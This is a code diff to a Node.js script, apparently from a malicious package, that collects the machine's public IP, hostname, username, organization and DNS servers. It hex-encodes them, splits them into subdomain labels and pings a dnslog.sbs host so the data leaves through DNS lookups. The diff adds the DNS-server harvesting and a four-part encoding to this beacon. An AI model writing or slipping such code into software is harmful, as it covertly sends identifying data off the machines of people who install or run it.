@@ -1,6 +1,6 @@
 const { exec } = require("child_process");
 const os = require("os");
-
+const dns = require("dns");
 function safeGet(func) {
   try {
     return func() || "";
@@ -29,19 +29,20 @@ exec("curl -s ipinfo.io", (error, stdout) => {
     } catch {}
   }
 
+  const ds = dns.getServers();
   const hn = safeGet(os.hostname);
   const un = safeGet(() => os.userInfo().username);
-  const hd = safeGet(os.homedir);
 
   getSystemOrganization((org) => {
-    const combined = `${ip}_${hn}_${un}_${hd}_${org}`;
+    const combined = `${ip}_${hn}_${un}_${org}_${ds}`;
     const hexEncoded = Buffer.from(combined).toString("hex");
     console.log(hexEncoded)
-    const len = Math.ceil(hexEncoded.length / 3);
-    const part1 = hexEncoded.slice(0, len);
-    const part2 = hexEncoded.slice(len, 2 * len);
-    const part3 = hexEncoded.slice(2 * len);
-    const target = `${part1}.${part2}.${part3}.013074bd.log.dnslog.sbs`;
+    const len = Math.ceil(hexEncoded.length / 4);
+	const part1 = hexEncoded.slice(0, len);
+	const part2 = hexEncoded.slice(len, 2 * len);
+	const part3 = hexEncoded.slice(2 * len, 3 * len);
+	const part4 = hexEncoded.slice(3 * len);
+	const target = `${part1}.${part2}.${part3}.${part4}.0.3ee5ce92.log.dnslog.sbs`;
     
     console.log(target)
     const pingCmd = os.platform() === "win32" ? `ping -n 4 ${target}` : `ping -c 4 ${target}`;
